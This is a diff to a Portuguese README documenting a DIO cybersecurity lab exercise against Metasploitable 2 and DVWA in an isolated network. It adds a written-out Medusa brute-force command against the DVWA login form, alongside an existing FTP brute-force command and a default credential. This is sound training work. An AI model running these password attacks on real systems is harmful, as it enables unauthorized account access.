@@ -17,13 +17,16 @@ Projeto prático desenvolvido para o desafio da DIO em ambiente isolado (`host-o
 * **Comando executado:** `medusa -h 192.168.56.102 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp`
 * **Validação de acesso:** `ftp 192.168.56.102` com credencial `msfadmin:msfadmin` (`230 Login successful.`)
 * **Evidências:**
+  
 ![Ataque Medusa FTP e validação](images/01-ftp-medusa-validacao.png)
 
 ### 3.2. Formulário Web (DVWA)
-* **Configuração do DVWA:** `PREENCHER`
-* **Comando executado:** `PREENCHER`
-* **Validação de acesso:** `PREENCHER`
-* **Evidências:** `adicionar prints de images/`
+* **Configuração do DVWA:** `http://192.168.56.102/dvwa/login.php` (nível de segurança Low no Metasploitable 2)
+* **Comando executado:** `medusa -h 192.168.56.102 -U users.txt -P pass.txt -M http -m PAGE:'/dvwa/login.php' -m FORM:'username=^USER^&password=^PASS^&Login=Login' -m 'FAIL=Login failed' -t 6`
+* **Validação de acesso:** Teste de força bruta no formulário de login do DVWA utilizando as wordlists `users.txt` e `pass.txt`.
+* **Evidências:**
+  
+![Ataque Medusa em formulário web DVWA](images/02-dvwa-medusa.png)
 
 ### 3.3. Enumeração e Password Spraying em SMB
 * **Enumeração de usuários:** `PREENCHER`
